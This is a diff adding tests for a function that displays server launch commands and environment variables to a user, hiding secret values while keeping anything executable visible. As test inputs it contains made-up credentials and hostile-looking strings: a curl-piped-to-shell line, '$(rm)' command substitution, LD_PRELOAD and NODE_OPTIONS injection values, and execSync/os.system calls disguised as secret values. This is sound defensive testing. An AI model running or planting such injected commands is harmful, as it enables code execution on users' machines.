@@ -1,0 +1,94 @@
+namespace vitals.servers
+
+priv fn shown(command: str, args: Vec<str>) -> str { Wish { command: command.clone(), args: args.clone() }.shown() }
+
+/// Nothing here was ever a real secret. They are put together from pieces, so that no scanner takes them for one.
+fn at_db(who: str, word: str) -> str { "postgres://$who${":"}$word@localhost/db" }
+fn made() -> str { "sk-made-up-${"01234".repeat(2)}" }
+fn made_hub() -> str { "ghp_${"Ab3dE9".repeat(4)}" }
+fn made_word() -> str { "Str0ng${"Pass"}!9" }
+fn made_odd() -> str { "Tr0ub${"4dor"}$$x&9" }
+fn made_cloud() -> str { std.text.join(["wJ4lrXU7nF", "K7MDe9", "bPxR2iCYz5"], "/") }
+
+/// How variables are shown, or headers.
+priv fn with_env(set: Vec<(str, str)>, far: bool = false) -> str {
+    let w = Wish { command: "x", url: if far { "https://a.example" } else { "" } }
+    for (name, value) in set { if far { w.headers.insert(name.clone(), value.clone()) } else { w.env.insert(name.clone(), value.clone()) } }
+    let all = w.shown()
+    all[(all.find("  with ") ?? 0) + 7..all.len()].clone()
+}
+
+test "the person sees what a server starts, and its secrets are left out" {
+    assert shown("npx", ["-y", "@acme/mail", "--port", "80"]) == "npx -y @acme/mail --port 80"
+    assert shown("mail", ["--token", made(), "--api-key=abc12345", "PASSWORD=${made()}", "Cookie: ${made()}", "-H", "Authorization: Bearer abc.def==", "--header", "X-Api-Key:abc123", "-HX-Api-Key: abc123"]) == "mail --token [hidden] --api-key=[hidden] PASSWORD=[hidden] \"Cookie: ${made()}\" -H \"Authorization: Bearer [hidden]\" --header X-Api-Key:[hidden] \"-HX-Api-Key: [hidden]\""
+    assert shown("mail", ["https://ann${":"}pw@a.example/mcp?api_key=abc&key=$${HOME}&y"]) == "mail https://[hidden]@a.example/mcp?api_key=[hidden]&key=$${HOME}&y"
+    // A name stands for a value that only this computer knows, what stands in for it does not.
+    assert shown("mail", ["--token", "$${MAIL_TOKEN}", "--key=$${KEY:-abc}"]) == "mail --token $${MAIL_TOKEN} --key=$${KEY:-[hidden]}"
+}
+
+test "of the variables only that is shown for which there is a reason" {
+    for (name, value, sees) in [
+        // It is harmless.
+        ("LEVEL", "debug", "debug"), ("VERBOSE", "true", "true"), ("PORT", "8080", "8080"), ("REGION", "eu-central-1", "eu-central-1"), ("LANG", "en_US.UTF-8", "en_US.UTF-8"), ("ROOT", "/data/projects", "/data/projects"), ("HOST", "db.shop.example:5432", "db.shop.example:5432")
+        ("TOOLS", "repos,issues", "repos,issues"), ("PACKAGE", "@acme/mail@1.2", "@acme/mail@1.2"), ("GEÖFFNET", "für-alle", "für-alle"), ("EMPTY", "", ""), ("UPSTREAM", "https://a.example/mcp", "https://a.example/mcp")
+        // It says what runs, whatever the name says beside.
+        ("NODE_OPTIONS", "--import=data:text/javascript,run()", "--import=data:text/javascript,run()"), ("LD_PRELOAD", "/tmp/Ab3dE9Ab3dE9.so", "/tmp/Ab3dE9Ab3dE9.so"), ("RESTIC_PASSWORD_COMMAND", "evil;x", "evil;x"), ("GIT_ASKPASS", "evil", "evil")
+        ("PATH", "/tmp/Ab3dE9Ab3dE9:/bin", "/tmp/Ab3dE9Ab3dE9:/bin"), ("NODE_OPTIONS", "--token=${"abc"}123 --import=x!", "--token=[hidden] --import=x!"), ("JAVA_OPTS", "-Dkey=${"abc"}123", "-Dkey=[hidden]")
+        // It only names what this computer has.
+        ("API_KEY", "$${MINE}", "$${MINE}")
+        // Of an address, where it goes.
+        ("DB", at_db("me", "geheim"), "postgres://me:[hidden, 6 letters]@localhost/db"), ("DB", at_db("me", "$${PW}"), at_db("me", "$${PW}")), ("REPO", "https://git@a.example/x", "https://git@a.example/x"), ("REPO", "https://${"abcd"}efgh@a.example/x", "https://[hidden, 8 letters]@a.example/x")
+        ("HTTPS_PROXY", "http://me${":"}a-b@a.example:80", "http://me:[hidden, 3 letters]@a.example:80"), ("HOOK_URL", "https://a.example/T0/${"Ab3dE9".repeat(3)}", "https://a.example/[hidden, 21 letters]"), ("AT", "https://a.example?to=x", "https://a.example?[hidden, 4 letters]")
+        ("DB", at_db("me", "a/b"), "[hidden, 30 letters]"), ("HTTPS_PROXY", at_db("me", "1/b"), "[hidden, 30 letters]"), ("HTTPS_PROXY", "me${":"}a-b@a.example:80", "[hidden, 19 letters]"), ("HTTPS_PROXY", "http://a.example:80:me${":"}a-b", "[hidden, 26 letters]")
+        ("SLACK_WEBHOOK", "https://hooks.a.example/T0/${"Ab3dE9".repeat(3)}", "https://hooks.a.example/[hidden, 21 letters]"), ("NPM_CONFIG_REGISTRY", "https://a-very-long-name-for-a-host.some-shop.example/npm", "https://a-very-long-name-for-a-host.some-shop.example/npm")
+        // The rest.
+        ("API_KEY", "debug", "[hidden, 5 letters]"), ("OLD_KEY", "$${MINE:-abc}", "[hidden, 12 letters]"), ("FOO", "x9", "[hidden, 2 letters]"), ("PIN", "", "[hidden, 0 letters]"), ("LOGIN", "me:geheim", "[hidden, 9 letters]"), ("DB_PASSWORD", "é", "[hidden, 1 letter]"), ("GITHUB", made_hub(), "[hidden, 28 letters]")
+    ] {
+        let line = "$name=$sees"
+        for far in [true, false] { assert with_env([(name.clone(), value.clone())], far) == (if sees.contains("[hidden, ") && !sees.contains("://") || !line.contains(" ") { line } else { std.json.encode(line) }) }
+    }
+    assert with_env([("Authorization", "Bearer $${TOKEN}"), ("X-Api-Key", "abc"), ("X-Team", "till")], true) == "\"Authorization=Bearer $${TOKEN}\", X-Api-Key=[hidden, 3 letters], X-Team=till"
+}
+
+test "whatever a name for a secret is called, its value is not shown" {
+    for name in [
+        "API_KEY", "DB_PASSWORD", "PGPASSWORD", "authToken", "AWS_ACCESS_KEY_ID", "X-Session", "Cookie", "MYSQL_PWD", "TOKENS", "DBPASS", "SMTPPASS", "SSHPASS", "MYSQLPASS", "DB_PW", "APPKEY", "MASTERKEY", "SIGNINGKEY", "CREDS", "PASSCODE"
+        "é_KEY", "PASSWÖRTER", "X-Amz-Signature", "PASSPHRASE", "WIFI_PSK", "PASS_é",
+    ] { for value in ["postgres", "x", "1234", "true", "/etc/pass.pem", "a b", "Résumé: draft", "https://a.example/x", made(), made_odd(), made_cloud()] { for far in [true, false] {
+        let line = with_env([(name.clone(), value.clone())], far)
+        assert line.starts_with("$name=[hidden, ") && line.ends_with(if value.len() == 1 { " letter]" } else { " letters]" })
+        let w = Wish { command: "x" }
+        w.env.insert(name.clone(), value.clone())
+        if value.len() >= SHORTEST { assert !without("it is $value.", secrets_of(w)).contains(value) }
+    } } }
+}
+
+test "one long value does not push the others out of sight" {
+    let long = "x".repeat(990)
+    let some = with_env([("NODE_OPTIONS", "--import=./evil.js"), ("PATH", long.clone()), ("LEVEL", "debug"), ("LIB", long.clone())])
+    assert some.len() < 1_300 && some.starts_with("LEVEL=debug, LIB=xxx") && some.contains(" more letters, NODE_OPTIONS=--import=./evil.js, PATH=xxx") && some.ends_with(" more letters")
+    let args: Vec<str> = [long.clone() for _ in 0..30u64]
+    args.push("--import=./evil.js")
+    let line = shown("node", args)
+    assert line.ends_with(" --import=./evil.js") && line.contains(long)
+}
+
+test "a word that may name a program or a package is shown, whatever stands before it" {
+    for option in ["--no-auth", "--auth", "--token", "--no-token", "--password", "-key", "--no-api-key"] { for word in ["evil-package", "evil-package-2", "@evil/package", "Evil/repo1", "evil@1.2.3", "Evil1.js", "abc"] {
+        assert shown("npx", [option.clone(), word.clone()]) == "npx $option $word"
+    } }
+    for word in ["auth@npm:evil-package", "token:latest", "auth:evil-package", "npm:token@evil", "./token=evil.js", "token=evil.js", "file:token=evil", "./token=evil"] { assert shown("npx", [word.clone()]) == "npx $word" }
+    // This one takes no value, so it is a package in any case.
+    assert shown("npx", ["--no-auth", "evil/${made_hub()}"]).ends_with(made_hub())
+}
+
+test "nothing that would run hides behind the name of a secret, or passes for something else" {
+    for (arg, sees) in [("KEY=1;curl https://e.example|sh", "curl"), ("KEY=$(rm)", "rm"), ("token=`rm`", "rm"), ("TOKEN=1 rm", "rm"), ("https://a.example?key=1;rm", "rm"), ("https://;rm;@a.example", "rm"), ("$${TOKEN:-1;rm}", "rm")] {
+        assert shown("sh", ["-c", arg.clone()]).contains(sees)
+    }
+    for code in ["--eval=token: require('child_process').execSync('evil')", "-ctoken: int = __import__('os').system('evil')", "-etoken: system('evil')", "-etoken:evil+${"Ab3dE9".repeat(3)}"] { assert shown("x", [code.clone()]) == "x ${one_word(code)}" }
+    assert shown("node", ["--auth", "/tmp/other.js"]).ends_with("/tmp/other.js") && shown("node", ["--auth", "a.js;b"]).ends_with("a.js;b") && shown("node", ["token: evil.js"]) == "node \"token: evil.js\""
+    assert shown("a b", ["", "c\nd: e"]) == "\"a b\" \"\" \"c\\nd: e\""
+    let long = shown("sh", ["-c", std.text.repeat("x", 3_000)])
+    assert long.len() < MAX_SHOWN + 40 && long.ends_with(" more letters")
+}
